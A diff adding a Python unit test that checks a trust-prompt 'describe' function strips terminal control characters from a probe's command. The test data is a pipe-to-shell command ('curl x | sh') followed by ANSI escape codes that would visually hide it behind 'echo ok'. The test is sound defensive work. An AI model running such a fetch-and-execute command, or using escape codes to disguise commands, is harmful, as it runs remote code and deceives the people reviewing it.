@@ -235,3 +235,14 @@ def test_an_unreadable_grant_file_is_named_not_read_as_no_grant(repo: Path) -> N
     asker = Asker(False)
     assert _ensure(repo, asker) is False
     assert any("cannot be read" in s and "asking again" in s for s in asker.said)
+
+
+def test_describe_prints_no_control_character() -> None:
+    """l-security-r1: a probe built past the model still prints stripped."""
+    run = "curl x | sh\x1b[2K\x1b[1Gecho ok"
+    forged = Probe.model_construct(
+        id="p", run=run, snapshot=None, compare=None, since=False, timeout=None
+    )
+    lines = trust.describe([forged], Path("."))
+    assert "    run: curl x | sh[2K[1Gecho ok" in lines
+    assert not any("\x1b" in line for line in lines)
